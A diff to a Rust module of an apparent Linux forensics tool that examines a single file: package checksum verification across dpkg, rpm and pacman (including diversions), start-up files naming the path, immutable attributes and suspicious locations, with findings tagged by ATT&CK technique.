@@ -9,19 +9,27 @@
 //! or have it open, what starts it, and what is inside: a program's libraries and packed parts, a
 //! script's signs, addresses and commands in its text.
 //!
-//! It only reads, and leaves the access time alone (O_NOATIME). A finding is a reason to look, with the
-//! technique it fits; what is ordinary is said to be ordinary.
+//! It only reads, and as root it leaves the access times of the files it reads as they are, wherever the
+//! file system knows O_NOATIME; that a directory was listed shows. So the package manager isn't asked to
+//! verify a package, which reads every file of it: its database says what the checksum should be. A
+//! finding is a reason to look, with the technique it fits; what is ordinary is said to be ordinary.
 
 use std::collections::BTreeSet;
+use std::io::Read;
+use std::os::unix::ffi::OsStrExt;
 use std::os::unix::fs::{FileTypeExt, MetadataExt};
+use std::path::{Path, PathBuf};
 
 use serde::Serialize;
 
 use super::elf::{self, Elf};
 use super::hash::{self, Sums};
+use super::indicators::{homes, told};
 use super::timeline::{stamp, stat_of, Stat};
 use crate::distro::Family;
+use crate::fsys::Root;
 use crate::security::Ctx;
+use crate::sys::pkgverify::aliases;
 use crate::sys::preload::Level;
 use crate::util::{fmt_bytes, sanitize};
 
@@ -230,84 +238,327 @@ fn users_of(dev: u64, ino: u64) -> Vec<(i32, String, String)> {
     out
 }
 
-/// The files that start things, or let somebody in, where a path can be named: (file, line).
-fn starters(ctx: &Ctx, path: &str) -> Vec<(String, String)> {
-    let mut files: Vec<String> = ["/etc/crontab", "/etc/anacrontab", "/etc/rc.local", "/etc/rc.d/rc.local", "/etc/profile", "/etc/bash.bashrc", "/etc/bashrc", "/etc/environment", "/etc/ld.so.preload", "/etc/sudoers", "/etc/inittab"].map(String::from).to_vec();
-    for d in [
-        "/etc/systemd/system", "/usr/lib/systemd/system", "/run/systemd/system", "/etc/systemd/user", "/usr/lib/systemd/user", "/etc/cron.d", "/etc/cron.hourly", "/etc/cron.daily", "/etc/cron.weekly", "/etc/cron.monthly", "/var/spool/cron", "/var/spool/cron/crontabs", "/etc/profile.d",
-        "/etc/udev/rules.d", "/etc/xdg/autostart", "/etc/sudoers.d", "/etc/pam.d", "/etc/init.d", "/etc/modprobe.d", "/etc/logrotate.d", "/etc/update-motd.d", "/etc/NetworkManager/dispatcher.d", "/etc/apt/apt.conf.d", "/etc/polkit-1/rules.d",
-    ] {
-        for n in ctx.root.list(d) {
-            let p = format!("{d}/{n}");
-            // drop-in directories hold the ExecStart that counts
-            if n.ends_with(".d") {
-                files.extend(ctx.root.list(&p).into_iter().map(|x| format!("{p}/{x}")));
-            } else {
-                files.push(p);
-            }
-        }
-    }
-    for h in crate::sys::preload::homes(&ctx.root) {
-        files.extend([".bashrc", ".bash_profile", ".profile", ".bash_login", ".zshrc", ".zshenv", ".ssh/rc", ".ssh/authorized_keys", ".bash_logout"].iter().map(|f| format!("{h}/{f}")));
-        for d in [".config/systemd/user", ".config/autostart"] {
-            files.extend(ctx.root.list(&format!("{h}/{d}")).into_iter().map(|n| format!("{h}/{d}/{n}")));
-        }
-    }
-    let mut out = Vec::new();
-    for f in files {
-        if f == path {
-            out.push((f, "the file itself is in a place whose files are started".into()));
-            continue;
-        }
-        let Some(t) = ctx.root.read_start(&f) else { continue };
-        for (i, l) in t.lines().enumerate() {
-            let l = l.trim();
-            // the whole path, not the start of a longer one
-            let named = l.match_indices(path).any(|(at, _)| !l[at + path.len()..].starts_with(|c: char| c.is_alphanumeric() || "._-/".contains(c)) && !l[..at].ends_with(|c: char| c.is_alphanumeric() || "._/".contains(c)));
-            if named && !l.starts_with('#') && out.len() < 40 {
-                out.push((format!("{f}:{}", i + 1), sanitize(&crate::util::ellipsize(l, 200))));
-            }
-        }
+/// A path as it is shown: seen from the root, without control characters, and a byte that is no letter in
+/// any language as \xff, so that two names that differ look different.
+pub(super) fn shown(root: &Root, p: &Path) -> String {
+    let mut out = String::from("/");
+    for part in p.strip_prefix(&root.0).unwrap_or(p).as_os_str().as_bytes().utf8_chunks() {
+        out.push_str(&sanitize(part.valid()));
+        part.invalid().iter().for_each(|b| out.push_str(&format!("\\x{b:02x}")));
     }
     out
 }
 
-/// The package a file belongs to and what the package manager finds changed about it: (what to show, it is
-/// packaged, a note where it differs).
-fn package(ctx: &Ctx, path: &str) -> (String, bool, Option<Note>) {
-    let first = |o: crate::util::Output| o.ok().then(|| o.out.lines().next().unwrap_or("").trim().to_string()).filter(|l| !l.is_empty());
-    let differs = |what: String| Some(Note { level: Level::Alert, what, why: "a program or library that isn't what its package installed was replaced or patched (T1554)".into() });
-    match ctx.family {
-        Family::Debian => {
-            let Some(l) = crate::sys::pkgverify::aliases(path).iter().find_map(|p| first(ctx.cmd(&["dpkg", "-S", "--", p]))) else { return ("none: no package installed it".into(), false, None) };
-            let pkg = l.split(": ").next().unwrap_or("").split(',').next().unwrap_or("").trim().to_string();
-            let v = ctx.cmd(&["dpkg", "--verify", &pkg]);
-            // "??5??????   /usr/bin/x": 5 is the checksum; a c marks a configuration file
-            let bad = v.out.lines().find(|l| crate::sys::pkgverify::aliases(path).iter().any(|p| l.ends_with(&format!(" {p}")))).map(str::to_string);
-            match bad {
-                Some(l) if l.split_whitespace().nth(1) == Some("c") => (format!("{pkg}; a configuration file, changed since"), true, None),
-                Some(_) => (format!("{pkg}; its content differs from the package's"), true, differs(format!("its content isn't what the package {pkg} installed"))),
-                None => (format!("{pkg}; as installed"), true, None),
-            }
-        }
-        Family::Rhel => {
-            let Some(pkg) = first(ctx.cmd(&["rpm", "-qf", "--qf", "%{NAME}\n", "--", path])).filter(|p| !p.contains("not owned")) else { return ("none: no package installed it".into(), false, None) };
-            let v = ctx.cmd(&["rpm", "-Vf", "--nodeps", "--noscripts", "--", path]);
-            match v.out.lines().find(|l| l.ends_with(&format!(" {path}"))) {
-                Some(l) if l.split_whitespace().nth(1) == Some("c") => (format!("{pkg}; a configuration file, changed since"), true, None),
-                Some(l) if l.get(..9).is_some_and(|f| f.contains('5')) => (format!("{pkg}; its content differs from the package's"), true, differs(format!("its content isn't what the package {pkg} installed"))),
-                Some(l) => (format!("{pkg}; rights or times differ from the package's ({})", l.split_whitespace().next().unwrap_or("")), true, None),
-                None => (format!("{pkg}; as installed"), true, None),
-            }
-        }
-        Family::Arch => {
-            let Some(pkg) = first(ctx.cmd(&["pacman", "-Qqo", "--", path])) else { return ("none: no package installed it".into(), false, None) };
-            let v = ctx.cmd(&["pacman", "-Qkk", &pkg]);
-            let bad = v.out.lines().chain(v.err.lines()).any(|l| l.contains(path) && (l.contains("SHA256 checksum mismatch") || l.contains("Size mismatch")));
-            if bad { (format!("{pkg}; its content differs from the package's"), true, differs(format!("its content isn't what the package {pkg} installed"))) } else { (format!("{pkg}; as installed"), true, None) }
-        }
-        Family::Other => ("unknown: this distribution's packages can't be asked".into(), false, None),
+/// PATH with the links on the way to it followed; the last name stays, as a link can be what is examined.
+fn resolved(root: &Root, path: &str) -> String {
+    let (dir, name) = path.rsplit_once('/').unwrap_or(("", path));
+    let real = |p: &str| std::fs::canonicalize(root.p(p)).ok();
+    match (real(dir), real("/")) {
+        (Some(d), Some(r)) => format!("{}/{name}", d.strip_prefix(r).map_or(String::new(), |d| if d.as_os_str().is_empty() { String::new() } else { format!("/{}", d.to_string_lossy()) })),
+        _ => path.to_string(),
     }
+}
+
+/// The names a file goes by in a package's list, a job or a start-up entry: the one given, the one with
+/// the links on the way followed, and both with or without /usr, where that is the same directory.
+fn names_of(root: &Root, path: &str) -> Vec<String> {
+    let at = resolved(root, path);
+    let mut v = vec![path.to_string()];
+    for n in [at.clone()].into_iter().chain(aliases(path)).chain(aliases(&at)) {
+        if !v.contains(&n) && resolved(root, &n) == at {
+            v.push(n);
+        }
+    }
+    v
+}
+
+/// What is in a directory, sorted, up to `most` entries of it.
+fn inside(dir: &Path, most: usize) -> Vec<PathBuf> {
+    let mut v: Vec<PathBuf> = std::fs::read_dir(dir).into_iter().flatten().flatten().take(most).map(|e| e.path()).collect();
+    v.sort();
+    v
+}
+
+/// The start of a start-up file, 16 MiB as [`Root::read_start`] reads, with its access time left as it is.
+/// A link is followed, as whatever starts it does; not to what the kernel makes up, where reading can
+/// take something away (/proc/kmsg).
+fn start_of(p: &Path) -> Option<Vec<u8>> {
+    let real = std::fs::canonicalize(p).ok()?;
+    if real.starts_with("/proc") || real.starts_with("/sys") {
+        return None;
+    }
+    let mut b = Vec::new();
+    hash::open_quietly(&real).ok()?.take(16 << 20).read_to_end(&mut b).ok()?;
+    Some(b)
+}
+
+/// The most start-up files of one home that are read, and the most bytes: its owner chooses how many there
+/// are and how large.
+const HOME_FILES: usize = 2000;
+const HOME_BYTES: usize = 256 << 20;
+
+/// The files that start things, or let somebody in, where one of these names of a file stands: (file,
+/// line, the passwords in it left out); and the homes that have more of them than are read.
+fn starters(ctx: &Ctx, names: &[String]) -> (Vec<(String, String)>, Vec<String>) {
+    let root = &ctx.root;
+    let mut files: Vec<PathBuf> = ["/etc/crontab", "/etc/anacrontab", "/etc/rc.local", "/etc/rc.d/rc.local", "/etc/profile", "/etc/bash.bashrc", "/etc/bashrc", "/etc/environment", "/etc/ld.so.preload", "/etc/sudoers", "/etc/inittab"].map(|f| root.p(f)).to_vec();
+    // drop-in directories hold the ExecStart that counts
+    let with_drop_ins = |dir: &Path, most: usize| -> Vec<PathBuf> { inside(dir, most).into_iter().flat_map(|p| if p.as_os_str().as_bytes().ends_with(b".d") { inside(&p, most) } else { vec![p] }).take(most).collect() };
+    for d in [
+        "/etc/systemd/system", "/usr/lib/systemd/system", "/run/systemd/system", "/etc/systemd/user", "/usr/lib/systemd/user", "/etc/cron.d", "/etc/cron.hourly", "/etc/cron.daily", "/etc/cron.weekly", "/etc/cron.monthly", "/var/spool/cron", "/var/spool/cron/crontabs", "/etc/profile.d",
+        "/etc/udev/rules.d", "/etc/xdg/autostart", "/etc/sudoers.d", "/etc/pam.d", "/etc/init.d", "/etc/modprobe.d", "/etc/logrotate.d", "/etc/update-motd.d", "/etc/NetworkManager/dispatcher.d", "/etc/apt/apt.conf.d", "/etc/polkit-1/rules.d",
+    ] {
+        files.extend(with_drop_ins(&root.p(d), usize::MAX));
+    }
+    let own: Vec<PathBuf> = names.iter().map(|n| root.p(n)).collect();
+    let mut out = Vec::new();
+    // the bytes of one file, 0 when it can't be read
+    let mut look = |f: &Path| {
+        if own.iter().any(|p| p == f) {
+            out.push((shown(root, f), "the file itself is in a place whose files are started".into()));
+            return 0;
+        }
+        let Some(b) = start_of(f) else { return 0 };
+        for (i, l) in String::from_utf8_lossy(&b).lines().enumerate() {
+            let l = l.trim();
+            // the whole path, not the start of a longer one
+            let named = |path: &str| l.match_indices(path).any(|(at, _)| !l[at + path.len()..].starts_with(|c: char| c.is_alphanumeric() || "._-/".contains(c)) && !l[..at].ends_with(|c: char| c.is_alphanumeric() || "._/".contains(c)));
+            if out.len() < 40 && !l.starts_with('#') && names.iter().any(|n| named(n)) {
+                out.push((format!("{}:{}", shown(root, f), i + 1), sanitize(&crate::util::ellipsize(&told(l, false), 200))));
+            }
+        }
+        b.len()
+    };
+    files.iter().for_each(|f| {
+        look(f);
+    });
+    let mut more = Vec::new();
+    for h in homes(root) {
+        let mut files: Vec<PathBuf> = [".bashrc", ".bash_profile", ".profile", ".bash_login", ".zshrc", ".zshenv", ".ssh/rc", ".ssh/authorized_keys", ".bash_logout"].iter().map(|f| h.join(f)).collect();
+        for d in [".config/systemd/user", ".config/autostart"] {
+            files.extend(with_drop_ins(&h.join(d), HOME_FILES + 1));
+        }
+        let mut left = HOME_BYTES;
+        for (i, f) in files.iter().enumerate() {
+            if left == 0 || i >= 2 * HOME_FILES {
+                more.push(shown(root, &h));
+                break;
+            }
+            left = left.saturating_sub(look(f));
+        }
+    }
+    (out, more)
+}
+
+/// What the package manager has on record about a file.
+#[derive(Debug, Default, PartialEq)]
+struct Record {
+    pkg: String,
+    /// The checksum it was installed with, in hex. None for a link and a directory, and for what the
+    /// package manager doesn't note.
+    sum: Option<String>,
+    /// One of the package's configuration files, which are there to be changed.
+    config: bool,
+    /// What differs besides the content: its mode, its owner, where a link leads.
+    differs: Vec<&'static str>,
+}
+
+/// The package a file belongs to and what is changed about it: (what to show, it is packaged, what to note).
+fn package(ctx: &Ctx, names: &[String], sums: Option<&Sums>) -> (String, bool, Vec<Note>) {
+    // by its length, the recorded checksum says which one it is
+    let same = |sum: &str| sums.and_then(|s| match sum.len() { 32 => Some(s.md5 == sum), 40 => Some(s.sha1 == sum), 64 => Some(s.sha256 == sum), _ => None });
+    let mut notes = Vec::new();
+    let r = match ctx.family {
+        Family::Debian => by_dpkg(ctx, names, sums.is_some(), &same, &mut notes),
+        Family::Rhel => by_rpm(ctx, names, &same),
+        Family::Arch => by_pacman(ctx, names),
+        Family::Other => Err("this distribution's packages can't be asked".into()),
+    };
+    let r = match r {
+        Ok(Some(r)) => r,
+        Ok(None) => return ("none: no package installed it".into(), false, notes),
+        Err(e) => return (format!("unknown: {e}"), false, notes),
+    };
+    let pkg = sanitize(&r.pkg);
+    let content = r.sum.as_deref().and_then(same);
+    let state = match content {
+        Some(false) if r.config => "; a configuration file, changed since",
+        Some(false) => {
+            notes.push(Note { level: Level::Alert, what: format!("its content isn't what the package {pkg} installed"), why: "a program or library that isn't what its package installed was replaced or patched (T1554)".into() });
+            "; its content differs from the package's"
+        }
+        Some(true) => "; its content is as installed",
+        None if sums.is_some() => "; there is nothing on record to compare its content with",
+        None => "",
+    };
+    // another content has another size and time as well
+    let more: Vec<&str> = r.differs.into_iter().filter(|d| content != Some(false) || !matches!(*d, "size" | "modification time")).collect();
+    let differs = if more.is_empty() { String::new() } else { format!("; not as the package has it: {}", more.join(", ")) };
+    (format!("{pkg}{state}{differs}"), true, notes)
+}
+
+/// dpkg's record. It lists files under the names their packages were built with, so every name is asked
+/// for. Where a diversion is in place (dpkg-divert(1)), the file under the name isn't the one of the
+/// package that lists it: that one is where the diversion says. Only a file with `content` has a checksum
+/// to look for.
+fn by_dpkg(ctx: &Ctx, names: &[String], content: bool, same: &dyn Fn(&str) -> Option<bool>, notes: &mut Vec<Note>) -> Result<Option<Record>, String> {
+    // -S takes a pattern: the characters that make one stand for themselves
+    let ask = |names: &[String]| -> Result<(Vec<String>, Vec<Diversion>), String> {
+        let asked: Vec<String> = names.iter().map(|n| n.chars().flat_map(|c| "\\*?[".contains(c).then_some('\\').into_iter().chain([c])).collect()).collect();
+        let o = ctx.cmd(&["dpkg", "-S", "--"].into_iter().chain(asked.iter().map(String::as_str)).collect::<Vec<_>>());
+        // 1: one of the names, or all, are in no package
+        if matches!(o.code, 0 | 1) { Ok(listed(&o.out, names)) } else { Err(format!("dpkg can't be asked: {}", o.reason())) }
+    };
+    let bare = |p: &str| p.split(':').next().unwrap_or("").to_string();
+    let record = |pkgs: &[String], names: &[String]| {
+        if !content {
+            // a directory: many packages have the same
+            let more = if pkgs.len() > 1 { format!(" and {} more", pkgs.len() - 1) } else { String::new() };
+            return pkgs.first().map(|p| Record { pkg: bare(p) + &more, ..Default::default() });
+        }
+        let mut all = pkgs.iter().map(|p| recorded_by_dpkg(ctx, p, names));
+        // several packages can list one file
+        let first = all.next()?;
+        if first.sum.is_some() { Some(first) } else { all.find(|r| r.sum.is_some()).or(Some(first)) }
+    };
+    let (mut pkgs, moved) = ask(names)?;
+    if let Some(d) = moved.iter().find(|d| names.contains(&d.to)).filter(|_| pkgs.is_empty()) {
+        // the package's own file, out of the way: it is on record under the name it had
+        let old = names_of(&ctx.root, &d.from);
+        let (pkgs, _) = ask(&old)?;
+        let pkgs: Vec<String> = pkgs.into_iter().filter(|p| Some(bare(p)) != d.by).collect();
+        notes.push(Note { level: Level::Info, what: format!("it is the package's {}, moved here by {}", sanitize(&d.from), d.whose()), why: "another file has its place; `dpkg-divert --list` shows them all".into() });
+        return Ok(record(&pkgs, &old));
+    }
+    if let Some(d) = moved.iter().find(|d| names.contains(&d.from)) {
+        let others: Vec<String> = pkgs.iter().filter(|p| Some(bare(p)) != d.by).cloned().collect();
+        pkgs.retain(|p| Some(bare(p)) == d.by);
+        let to = sanitize(&d.to);
+        if pkgs.is_empty() {
+            let own = record(&others, names);
+            if own.as_ref().and_then(|r| r.sum.as_deref()).and_then(same) == Some(true) {
+                notes.push(Note { level: Level::Info, what: format!("{} is noted for it, but the package's own file is still here", d.whose()), why: "the next version of the package goes to the other name".into() });
+                return Ok(own);
+            }
+            let of = if others.is_empty() { "the package's own file".to_string() } else { format!("the file of {}", sanitize(&others.join(", "))) };
+            notes.push(Note { level: Level::Review, what: format!("it stands in place of {of}, which is now {to} ({})", d.whose()), why: "administrators keep a program of their own this way, and intruders a replaced one that the package check doesn't see (T1554, T1036.005)".into() });
+            return Ok(None);
+        }
+        if !others.is_empty() {
+            notes.push(Note { level: Level::Info, what: format!("it stands in place of the file of {}, which is now {to} ({})", sanitize(&others.join(", ")), d.whose()), why: "ordinary where one package replaces a file of another".into() });
+        }
+    }
+    Ok(record(&pkgs, names))
+}
+
+/// One diversion of dpkg's: whose it is (None: made here, by an administrator or somebody else who is
+/// root), and the two names.
+#[derive(Debug, PartialEq)]
+struct Diversion {
+    by: Option<String>,
+    from: String,
+    to: String,
+}
+
+impl Diversion {
+    fn whose(&self) -> String {
+        self.by.as_ref().map_or("a local diversion".into(), |p| format!("a diversion of the package {}", sanitize(p)))
+    }
+}
+
+/// What `dpkg -S` says: the packages that list one of these names, and the diversions. "PKG, PKG: PATH",
+/// and before it, for a diverted name, "diversion by PKG from: PATH" and "... to: PATH", or "local
+/// diversion from: PATH" and "... to: PATH".
+fn listed(out: &str, names: &[String]) -> (Vec<String>, Vec<Diversion>) {
+    let (mut pkgs, mut moved): (Vec<String>, Vec<Diversion>) = (Vec::new(), Vec::new());
+    for l in out.lines() {
+        let theirs = l.strip_prefix("diversion by ").and_then(|r| r.split_once(' ')).map(|(p, r)| (Some(p.to_string()), r));
+        if let Some((by, r)) = theirs.or_else(|| Some((None, l.strip_prefix("local diversion ")?))) {
+            if let Some(from) = r.strip_prefix("from: ") {
+                moved.push(Diversion { by, from: from.into(), to: String::new() });
+            } else if let (Some(to), Some(d)) = (r.strip_prefix("to: "), moved.last_mut()) {
+                d.to = to.into();
+            }
+        } else if let Some((p, _)) = l.split_once(": ").filter(|(_, f)| names.iter().any(|n| n == f)) {
+            pkgs.extend(p.split(", ").map(str::to_string));
+        }
+    }
+    (pkgs, moved)
+}
+
+/// The checksum dpkg noted for one of these names when it unpacked PKG ("libc6:amd64", "bash"): in the
+/// package's md5sums, and for a configuration file among its conffiles.
+fn recorded_by_dpkg(ctx: &Ctx, pkg: &str, names: &[String]) -> Record {
+    let bare = pkg.split(':').next().unwrap_or("");
+    let is_it = |f: &str| names.iter().any(|n| n.trim_start_matches('/') == f.trim_start_matches('/'));
+    let sums = [pkg, bare].iter().find_map(|p| ctx.root.read_string(&format!("/var/lib/dpkg/info/{p}.md5sums"))).unwrap_or_default();
+    let r = Record { pkg: bare.into(), ..Default::default() };
+    if let Some((h, _)) = sums.lines().filter_map(|l| l.split_once("  ")).find(|(_, f)| is_it(f)) {
+        return Record { sum: Some(h.into()), ..r };
+    }
+    // " /etc/bash.bashrc 3aa8b92d1dd6ddf4daaedc019662f1dc", and " obsolete" after some
+    let o = ctx.cmd(&["dpkg-query", "-W", "-f=${Conffiles}\n", "--", pkg]);
+    let conf = o.out.lines().filter_map(|l| l.trim().split_once(' ')).find(|(f, _)| is_it(f));
+    Record { sum: conf.and_then(|(_, h)| h.split(' ').next()).map(str::to_string), config: conf.is_some(), ..r }
+}
+
+/// rpm's record: it finds a file by any of its names, and lists it under the one its package has.
+fn by_rpm(ctx: &Ctx, names: &[String], same: &dyn Fn(&str) -> Option<bool>) -> Result<Option<Record>, String> {
+    // (RPMFILE_CONFIG; RPMVERIFY_FILEDIGEST: not set where the package says that the content changes)
+    const CONFIG: u32 = 1;
+    const CONTENT: u32 = 1;
+    let path = names[0].as_str();
+    let o = ctx.cmd(&["rpm", "-qf", "--qf", "[%{=NAME}\t%{FILENAMES}\t%{FILEDIGESTS}\t%{FILEFLAGS}\t%{FILEVERIFYFLAGS}\n]", "--", path]);
+    if !o.ok() {
+        return if o.out.contains("is not owned by any package") || o.err.contains("is not owned by any package") { Ok(None) } else { Err(format!("rpm can't be asked: {}", o.reason())) };
+    }
+    let is_it = same_file(&ctx.root, names);
+    let mut v: Vec<Record> = Vec::new();
+    for l in o.out.lines() {
+        let f: Vec<&str> = l.split('\t').collect();
+        let [pkg, file, sum, flags, verify] = f[..] else { continue };
+        if is_it(file) {
+            let set = |v: &str, bit: u32| v.parse::<u32>().is_ok_and(|v| v & bit != 0);
+            v.push(Record { pkg: pkg.into(), sum: Some(sum.to_string()).filter(|s| !s.is_empty() && set(verify, CONTENT)), config: set(flags, CONFIG), differs: Vec::new() });
+        }
+    }
+    // two packages can share a file (32 and 64 bits), and both list it
+    let at = v.iter().position(|r| r.sum.as_deref().and_then(same) == Some(true)).unwrap_or(0);
+    if v.is_empty() {
+        return Ok(None);
+    }
+    // a directory is in as many packages as have files there
+    let more = if v.len() > 1 && v.iter().all(|r| r.sum.is_none()) { format!(" and {} more", v.len() - 1) } else { String::new() };
+    let mut r = v.swap_remove(at);
+    r.pkg += &more;
+    // the rest by rpm itself, without the content, for which it would read every file of the package
+    let o = ctx.cmd(&["rpm", "-Vf", "--nofiledigest", "--nodeps", "--noscripts", "--", path]);
+    r.differs = crate::sys::pkgverify::parse_verify(&o.out).into_iter().find(|(f, _)| is_it(f)).map_or(Vec::new(), |(_, w)| crate::report::process::rpm_flags(&w));
+    Ok(Some(r))
+}
+
+/// Whether a name in a package's list is this file: one of its names, or one that leads to the same
+/// directory in a way of its own (/usr/sbin on Fedora 42 and later).
+fn same_file<'a>(root: &'a Root, names: &'a [String]) -> impl Fn(&str) -> bool + 'a {
+    let at = resolved(root, &names[0]);
+    move |f: &str| names.iter().any(|n| n == f) || f.rsplit('/').next() == at.rsplit('/').next() && resolved(root, f) == at
+}
+
+/// pacman's record: the list of the package's files that it keeps, packed, in its database (mtree(5)).
+fn by_pacman(ctx: &Ctx, names: &[String]) -> Result<Option<Record>, String> {
+    let o = ctx.cmd(&["pacman", "-Qqo", "--", &names[0]]);
+    let Some(pkg) = o.out.lines().next().map(str::trim).filter(|p| o.ok() && !p.is_empty()) else {
+        return if o.out.contains("No package owns") || o.err.contains("No package owns") { Ok(None) } else { Err(format!("pacman can't be asked: {}", o.reason())) };
+    };
+    let dir = format!("/var/lib/pacman/local/{}", ctx.cmd(&["pacman", "-Q", "--", pkg]).out.trim().replace(' ', "-"));
+    let is_it = same_file(&ctx.root, names);
+    let list = ctx.cmd(&["gzip", "-dc", "--", &format!("{dir}/mtree")]);
+    // "./usr/bin/\133 time=1792848325.0 size=59696 sha256digest=66cf…"
+    let line = list.out.lines().find(|l| l.split(' ').next().and_then(|f| f.strip_prefix('.')).is_some_and(|f| is_it(&crate::sys::storage::unescape(f))));
+    let sum = line.and_then(|l| l.split(' ').find_map(|w| w.strip_prefix("sha256digest=").or_else(|| w.strip_prefix("md5digest="))));
+    let files = ctx.root.read_string(&format!("{dir}/files")).unwrap_or_default();
+    let config = files.lines().skip_while(|l| *l != "%BACKUP%").skip(1).filter_map(|l| l.split('\t').next()).any(|f| is_it(&format!("/{f}")));
+    Ok(Some(Record { pkg: pkg.into(), sum: sum.map(str::to_string), config, differs: Vec::new() }))
 }
 
 /// Everything about `path`.
@@ -316,12 +567,27 @@ pub fn examine(ctx: &Ctx, path: &str) -> Result<Facts, String> {
     if !path.starts_with('/') {
         return Err("a whole path, please: it starts with /".into());
     }
+    let unreadable = |e: std::io::Error| crate::util::unreadable(&sanitize(path), &e);
     // a running program is examined as the kernel has it, whatever became of its file
     let runs = hash::running(&real);
-    let m = if runs.is_some() { std::fs::metadata(&real) } else { std::fs::symlink_metadata(&real) }.map_err(|e| crate::util::unreadable(path, &e))?;
+    let m = if runs.is_some() { std::fs::metadata(&real) } else { std::fs::symlink_metadata(&real) }.map_err(unreadable)?;
+    // where it is, whatever way led there
+    let names = names_of(&ctx.root, path);
+    let at = resolved(&ctx.root, path);
+    let within = |dirs: &[&str]| dirs.iter().any(|d| at.starts_with(d) || path.starts_with(d));
     let now = crate::util::now_epoch() as i64;
     let st = stat_of(path.to_string(), &m);
     let mut f = Facts { path: sanitize(path), size: m.len(), ..Default::default() };
+    let t = m.file_type();
+    let mut data: Vec<u8> = Vec::new();
+    if t.is_file() {
+        let mut h = hash::open_quietly(&real).map_err(unreadable)?;
+        if let Some((immutable, _)) = attributes(&h).filter(|(i, a)| *i || *a) {
+            f.rights.push(("Attributes".into(), if immutable { "immutable (chattr +i): not even root can change it before that is taken off" } else { "append only (chattr +a)" }.into()));
+            f.notes.push(Note { level: Level::Review, what: if immutable { "it is marked immutable" } else { "it is marked append only" }.into(), why: "administrators protect files this way, and intruders theirs against being removed (T1222.002)".into() });
+        }
+        f.sums = Some(hash::sums(&mut h, HASH_MAX, |b| { let n = b.len().min(INSIDE_MAX.saturating_sub(data.len())); data.extend_from_slice(&b[..n]); Ok(()) }).map_err(unreadable)?);
+    }
     let packaged = if let Some(pid) = runs {
         let was = std::fs::read_link(&real).map(|p| p.to_string_lossy().into_owned()).unwrap_or_default();
         let gone = was.ends_with(" (deleted)");
@@ -332,22 +598,22 @@ pub fn examine(ctx: &Ctx, path: &str) -> Result<Facts, String> {
             Some(None) => format!("none: no package installed {}", sanitize(&was)),
             None => "there is no package database to ask".into(),
         };
-        f.rights = vec![
+        f.rights.splice(0..0, [
             ("Runs as".into(), format!("process {pid} ({})", sanitize(&crate::util::read_trim(&format!("/proc/{pid}/comm"))))),
             ("Was at".into(), sanitize(&was)),
             ("Mode".into(), format!("{:04o}, owner {}", m.mode() & 0o7777, m.uid())),
-        ];
+        ]);
         if gone {
             f.notes.push(Note { level: Level::Review, what: "it still runs, but its file was deleted".into(), why: "ordinary after an update of its package; otherwise somebody wanted it gone (T1070.004). Copy it from here before the process ends".into() });
         }
         matches!(owner, Some(Some(_)))
     } else {
-        let i = crate::sys::fileperm::info(&real.to_string_lossy())?;
+        let i = crate::sys::fileperm::info(&real.to_string_lossy()).map_err(|e| sanitize(&e))?;
         f.kind = i.kind.clone();
-        let (pkg, packaged, differs) = package(ctx, path);
+        let (pkg, packaged, notes) = package(ctx, &names, f.sums.as_ref());
         f.package = pkg;
-        f.notes.extend(differs);
-        f.rights = crate::sys::fileperm::describe(&i);
+        f.notes.extend(notes);
+        f.rights.splice(0..0, crate::sys::fileperm::describe(&i).into_iter().map(|(k, v)| (k, sanitize(&v))));
         f.notes.extend(crate::sys::fileperm::mode_notes(&i, i.mode).into_iter().map(|what| Note { level: if packaged { Level::Info } else { Level::Review }, what, why: String::new() }));
         packaged
     };
@@ -356,36 +622,29 @@ pub fn examine(ctx: &Ctx, path: &str) -> Result<Facts, String> {
     }
     f.notes.extend(time_notes(&st, now, packaged, (m.mtime_nsec(), m.ctime_nsec())));
 
-    let t = m.file_type();
+    let temporary = within(&["/tmp/", "/var/tmp/", "/dev/shm/"]);
     if t.is_file() {
-        let h = hash::open_quietly(&real).map_err(|e| crate::util::unreadable(path, &e))?;
-        if let Some((immutable, _)) = attributes(&h).filter(|(i, a)| *i || *a) {
-            f.rights.push(("Attributes".into(), if immutable { "immutable (chattr +i): not even root can change it before that is taken off" } else { "append only (chattr +a)" }.into()));
-            f.notes.push(Note { level: Level::Review, what: if immutable { "it is marked immutable" } else { "it is marked append only" }.into(), why: "administrators protect files this way, and intruders theirs against being removed (T1222.002)".into() });
-        }
-        let mut data: Vec<u8> = Vec::new();
-        let mut h = h;
-        f.sums = Some(hash::sums(&mut h, HASH_MAX, |b| { let n = b.len().min(INSIDE_MAX.saturating_sub(data.len())); data.extend_from_slice(&b[..n]); Ok(()) }).map_err(|e| crate::util::unreadable(path, &e))?);
         look_inside(&mut f, &data, packaged, m.mode());
         f.used_by = users_of(m.dev(), m.ino());
-        if f.used_by.iter().any(|u| u.2.contains("runs it")) && !packaged && ["/tmp/", "/var/tmp/", "/dev/shm/"].iter().any(|d| path.starts_with(d)) {
+        if f.used_by.iter().any(|u| u.2.contains("runs it")) && !packaged && temporary {
             f.notes.push(Note { level: Level::Alert, what: "a program that runs from a temporary directory".into(), why: "installed software doesn't live there (T1059, T1036.005)".into() });
         }
     } else if t.is_symlink() {
         let to = std::fs::read_link(&real).map(|p| p.to_string_lossy().into_owned()).unwrap_or_default();
         f.notes.push(Note { level: Level::Info, what: format!("a link to {}", sanitize(&to)), why: "examine that file for its content".into() });
-    } else if (t.is_char_device() || t.is_block_device()) && !path.starts_with("/dev/") {
+    } else if (t.is_char_device() || t.is_block_device()) && !at.starts_with("/dev/") {
         f.notes.push(Note { level: Level::Review, what: "a device file outside /dev".into(), why: "a way around the rights on the real one, or a hiding place (T1564)".into() });
     }
-    let temporary = ["/tmp/", "/var/tmp/", "/dev/shm/"].iter().any(|d| path.starts_with(d));
     let name = path.rsplit('/').next().unwrap_or("");
     if !name.is_ascii() || name.ends_with(' ') || name.starts_with(' ') || name.chars().any(char::is_control) {
         f.notes.push(Note { level: Level::Review, what: format!("its name has unusual characters: {name:?}"), why: "a name made to be overlooked or mistaken for another (T1036.006)".into() });
     }
-    if name.starts_with('.') && ["/tmp/", "/var/tmp/", "/dev/", "/usr/", "/bin/", "/lib", "/etc/"].iter().any(|d| path.starts_with(d)) && !packaged {
+    if name.starts_with('.') && within(&["/tmp/", "/var/tmp/", "/dev/", "/usr/", "/bin/", "/lib", "/etc/"]) && !packaged {
         f.notes.push(Note { level: Level::Review, what: if temporary { "a hidden name in a temporary directory" } else { "a hidden name in a system directory" }.into(), why: "ls doesn't show it (T1564.001)".into() });
     }
-    f.started_by = starters(ctx, path);
